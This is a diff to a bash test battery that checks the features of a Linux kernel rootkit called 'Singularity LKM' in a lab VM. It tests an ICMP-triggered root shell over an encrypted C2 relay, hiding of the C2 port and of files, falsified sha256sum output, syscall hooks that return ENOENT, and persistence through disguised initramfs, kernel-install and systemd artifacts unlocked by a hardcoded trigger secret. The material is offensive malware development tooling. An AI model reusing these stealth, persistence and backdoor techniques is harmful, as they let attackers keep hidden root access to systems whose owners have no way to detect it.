@@ -1,5 +1,5 @@
 #!/bin/bash
-# 23-assertion E2E battery (C1-C19) for Singularity LKM
+# E2E battery (C1-C20-ish; per-run total varies with mode) for Singularity LKM
 # Run on target VM as lab user with sudo.
 # Build: C2_PORT=8443, HIDDEN_PORT=19999 (decoupled for listener bind)
 set -u
@@ -21,10 +21,19 @@ fi
 # A stale unlock token makes io_uring available and defeats the armed probe,
 # which would cause a duplicate insmod on an armed module. Remove any token
 # before probing.
-if [ -f "$(dirname "$0")/scripts/unlock.py" ] || [ -f /tmp/tk/scripts/unlock.py ]; then
-    UP=$( [ -f /tmp/tk/scripts/unlock.py ] && echo /tmp/tk/scripts/unlock.py || echo "$(dirname "$0")/scripts/unlock.py" )
+UP=""
+for cand in /tmp/tk/scripts/unlock.py /tmp/sing/scripts/unlock.py "$(dirname "$0")/scripts/unlock.py"; do
+    [ -f "$cand" ] && UP="$cand" && break
+done
+if [ -n "$UP" ]; then
     sudo -n -E TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}" \
         python3 "$UP" --remove >/dev/null 2>&1 || true
+    if sudo -n -E TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}" \
+        python3 "$UP" --verify >/dev/null 2>&1; then
+        bad "stale unlock token still valid after --remove"
+    else
+        ok "no stale unlock token"
+    fi
 fi
 
 # Try rmmod first so a fresh load works; if already loaded, that's fine too.
@@ -126,9 +135,13 @@ rm -f /tmp/jira_hidden /tmp/control_file
 echo "=== C9: kill -59 no-privesc (SpawnRoot removed v8.8) ==="
 # SpawnRoot/become_root removed — kill -59 must NOT escalate privileges.
 # Test: uid stays at non-root after kill -59; process may or may not survive.
-out=$(timeout 10 python3 -c 'import os; uid0=os.getuid(); os.kill(os.getpid(),59); print(os.getuid())' 2>/dev/null)
-# PASS if uid never became 0 (empty out is also OK — process killed = no privesc)
-echo "$out" | grep -q "^0$" && bad "privesc still works: uid→0" || ok "no-privesc-confirmed"
+out=$(timeout 10 python3 -c 'import os; uid0=os.getuid(); os.kill(os.getpid(),59); print(os.getuid())' 2>/dev/null); rc9=$?
+case "$rc9" in
+    0)  [ "$out" != "0" ] && ok "no-privesc-confirmed (uid=$out)" \
+            || bad "privesc still works: uid->0";;
+    187|137|139|143) ok "kill -59 killed the caller (no privesc)";;
+    *)  bad "C9 did not exercise (rc=$rc9 out='$out')";;
+esac
 
 echo "=== C10: oops (fixed grep: Oops:|kernel BUG at) ==="
 dlines=$(sudo -n dmesg 2>/dev/null | wc -l)
@@ -157,7 +170,14 @@ echo "=== C8: ICMP→PTY root shell (encrypted relay) ==="
 sudo -n pkill -f c2_session.py 2>/dev/null; sleep 1
 SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}"
 if [ -f "$NCH_DIR/c2_session.py" ]; then
-    sudo -n nohup python3 -u "$NCH_DIR/c2_session.py" --listen 8443 \
+    C2S="$NCH_DIR/c2_session.py"
+elif [ -f "$NCH_DIR/dist/c2_session.py" ]; then
+    C2S="$NCH_DIR/dist/c2_session.py"
+else
+    C2S=""
+fi
+if [ -n "$C2S" ]; then
+    sudo -n nohup python3 -u "$C2S" --listen 8443 \
         --secret "$SECRET" --auto-cmd 'id -u' > /tmp/result.txt 2>/tmp/c2.err &
     LPID=$!; sleep 1
     sudo -n -E TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
@@ -231,6 +251,37 @@ PY
         fd=$(python3 -c "import os;fd=os.open('$I',os.O_RDONLY);s=os.fstat(fd);print('%d %d' % (s.st_ino, s.st_size))" 2>/dev/null)
         [ "$fd" = "$_ino $_sz" ] && ok "fstat path agrees (ino+size)" \
             || bad "fstat leaked real values: $fd vs '$_ino $_sz'"
+        # C20: the write hook substitutes sha256sum output with the recorded
+        # baseline digest; a real digest here means the camouflage is absent.
+        got=$(sudo -n sha256sum "$I" 2>/dev/null | awk '{print $1}')
+        if [ -n "$_h" ] && [ -n "$got" ]; then
+            [ "$got" = "$_h" ] && ok "sha256 camouflage (baseline digest)" \
+                || bad "sha256 leak: got ${got:0:16} want ${_h:0:16}"
+        fi
+        # C21: bare renameat (264), openat2 (437) write intent, faccessat2 (439)
+        c21=$(sudo -n python3 - <<'PY2'
+import ctypes, os, struct
+libc = ctypes.CDLL(None, use_errno=True)
+def err(r):
+    return ctypes.get_errno() if r < 0 else 0
+src = b'/var/lib/.cache_hash'
+dst = b'/tmp/c21_moved'
+r = libc.syscall(264, -100, src, -100, dst)
+e1 = err(r)
+try: os.unlink('/tmp/c21_moved')
+except OSError: pass
+how = ctypes.create_string_buffer(24)
+struct.pack_into('QQQ', how, 0, os.O_WRONLY, 0, 0)
+r = libc.syscall(437, -100, b'/etc/initramfs/post-update.d/zz-netcore', how, 24)
+e2 = err(r)
+r = libc.syscall(439, -100, src, os.R_OK, 0)
+e3 = err(r)
+print('%d %d %d' % (e1, e2, e3))
+PY2
+)
+        [ "$c21" = "2 2 2" ] && ok "C21 renameat/openat2-wr/faccessat2 -> ENOENT" \
+            || bad "C21 oracle: $c21 (want '2 2 2')"
+
     fi
 fi
 
@@ -262,20 +313,22 @@ PY
 )
 sudo -n -E TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}" \
     python3 "$NCH_DIR/scripts/unlock.py" --remove >/dev/null 2>&1
-[ "$io2" != "38" ] && ok "unarmed control: io_uring available with token" \
-    || bad "io_uring still ENOSYS with token (unarmed control failed)"
+[ "$io2" = "0" ] && ok "unarmed control: io_uring available with token" \
+    || bad "io_uring errno=$io2 with token (unarmed control failed)"
 fi
 
 echo "=== C17: unlock token exposes artifacts ==="
 export TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}"
-if python3 "$NCH_DIR/scripts/unlock.py" --write >/dev/null 2>&1 && \
-   [ -f "$NCH_DIR/blob.bin" ]; then
-    ok "artifacts visible with token"
-    python3 "$NCH_DIR/scripts/unlock.py" --remove >/dev/null 2>&1
-    [ -f "$NCH_DIR/blob.bin" ] && bad "still visible after token removal" \
-        || ok "hidden again without token"
+PROBE=/tmp/.cache_wprobe
+sudo -n sh -c ": > $PROBE" 2>/dev/null
+[ -e "$PROBE" ] && bad "probe visible while armed" || ok "probe hidden while armed"
+if sudo -n -E TRIGGER_SECRET="$TRIGGER_SECRET" python3 "$NCH_DIR/scripts/unlock.py" --write >/dev/null 2>&1; then
+    [ -e "$PROBE" ] && ok "artifacts visible with token" || bad "unlock did not expose artifacts"
+    sudo -n rm -f "$PROBE" 2>/dev/null
+    sudo -n -E TRIGGER_SECRET="$TRIGGER_SECRET" python3 "$NCH_DIR/scripts/unlock.py" --remove >/dev/null 2>&1
+    [ -e "$PROBE" ] && bad "still visible after token removal" || ok "hidden again without token"
 else
-    bad "unlock did not expose artifacts"
+    bad "unlock token write failed"
 fi
 
 echo "=== C13: hidden C2 port filtered from /proc/net/tcp and ss ==="
@@ -378,6 +431,32 @@ tlate=$(python3 -c "import os;fd=os.open('/proc/sys/kernel/tainted',os.O_RDONLY)
 
 if [ "${NCH_BATTERY_UNINSTALL:-0}" = "1" ]; then
     echo "=== C19: uninstall idempotency (opt-in) ==="
+    # Stage the full artifact set the uninstall must remove (fresh creates
+    # are allowed while armed; existing files would be write-denied).
+    # Stage in the unlock window: the whole /var/lib/.cache_ prefix is
+    # write-protected while armed, so armed creates would be denied and every
+    # "removed" assertion below would be vacuous.
+    sudo -n -E TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}" \
+        python3 "$NCH_DIR/scripts/unlock.py" --write >/dev/null 2>&1
+    sudo -n mkdir -p /var/lib/.cache_sys /etc/initramfs/post-update.d /etc/kernel/install.d
+    sudo -n sh -c 'echo x > /var/lib/.cache_sys/blob.bin' 2>/dev/null
+    sudo -n sh -c 'echo x > /etc/initramfs/post-update.d/zz-netcore' 2>/dev/null
+    sudo -n sh -c 'echo x > /var/lib/.cache_helper' 2>/dev/null
+    sudo -n sh -c 'echo x > /var/lib/.cache_sysdata' 2>/dev/null
+    sudo -n sh -c 'echo x > /etc/kernel/install.d/99-nch-persist.install' 2>/dev/null
+    sudo -n sh -c 'echo x > /etc/systemd/system/kmod-net-mgr.service' 2>/dev/null
+    [ -e /var/lib/.cache_sys/blob.bin ] && STAGED=1 || STAGED=0
+    [ "$STAGED" = "1" ] && ok "window control: staged artifacts visible" \
+        || bad "window control failed (residue checks would be vacuous)"
+    sudo -n -E TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}" \
+        python3 "$NCH_DIR/scripts/unlock.py" --remove >/dev/null 2>&1
+    # Fail-closed negative: without TRIGGER_SECRET the uninstall must refuse
+    # and leave the protected artifacts in place.
+    if sudo -n env -u TRIGGER_SECRET bash "$NCH_DIR/persist/uninstall.sh" >/tmp/un0.log 2>&1; then
+        bad "uninstall without a token did not fail"
+    else
+        ok "uninstall refuses without a token"
+    fi
     sudo -n -E TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}" \
         bash "$NCH_DIR/persist/uninstall.sh" >/tmp/un1.log 2>&1; r1=$?
     sudo -n -E TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}" \
@@ -391,6 +470,10 @@ if [ "${NCH_BATTERY_UNINSTALL:-0}" = "1" ]; then
     [ -e /var/lib/.cache_hash ] && bad "baseline left behind" || ok "baseline removed"
     [ -e /etc/initramfs/post-update.d/zz-netcore ] && bad "update hook left behind" || ok "update hook removed"
     [ -d /var/lib/.cache_sys ] && bad "payload dir left behind" || ok "payload dir removed"
+    [ -e /var/lib/.cache_helper ] && bad ".cache_helper left behind" || ok ".cache_helper removed"
+    [ -e /var/lib/.cache_sysdata ] && bad ".cache_sysdata left behind" || ok ".cache_sysdata removed"
+    [ -e /etc/kernel/install.d/99-nch-persist.install ] && bad "kernel-install hook left behind" || ok "kernel-install hook removed"
+    [ -e /etc/systemd/system/kmod-net-mgr.service ] && bad "systemd unit left behind" || ok "systemd unit absent"
     sudo -n -E TRIGGER_SECRET="${TRIGGER_SECRET:-singtrig-dev-secret-32-bytes-ok!}" \
         python3 "$NCH_DIR/scripts/unlock.py" --remove >/dev/null 2>&1
     if python3 - "$NCH_DIR/persist" <<'PY'
@@ -409,7 +492,11 @@ for path in paths:
     if parts:
         _early, main, key = parts
         if key != 'cpio':
-            main = subprocess.run(DEC[key], input=main, capture_output=True).stdout
+            r = subprocess.run(DEC[key], input=main, capture_output=True)
+            if r.returncode != 0:
+                bad.append('%s: decompress rc=%d' % (path, r.returncode))
+                continue
+            main = r.stdout
         blob = _early + main
     else:
         blob = data
